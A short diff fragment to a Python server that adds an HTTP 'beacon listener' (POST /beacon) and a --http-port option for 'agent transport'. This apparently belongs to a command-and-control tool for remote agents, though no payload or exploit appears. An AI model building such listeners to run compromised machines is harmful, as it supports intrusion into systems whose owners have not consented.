+def serve(host: str, port: int, http_port: Optional[int] = None) -> None:
     st = ServerState()
+
+    if http_port:
+        start_beacon_listener(st, host, http_port)
+        print(f"[server] HTTP beacon listener on {host}:{http_port} "
+              f"(POST /beacon)")
 
     srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
@@ -652,5 +1137,7 @@ if __name__ == "__main__":
     ap = argparse.ArgumentParser()
     ap.add_argument("--host", default="0.0.0.0")
     ap.add_argument("--port", type=int, default=9001)
+    ap.add_argument("--http-port", type=int, default=None,
+                    help="also serve HTTP beacons (agent transport 'http')")
     args = ap.parse_args()
-    serve(args.host, args.port)
+    serve(args.host, args.port, args.http_port)
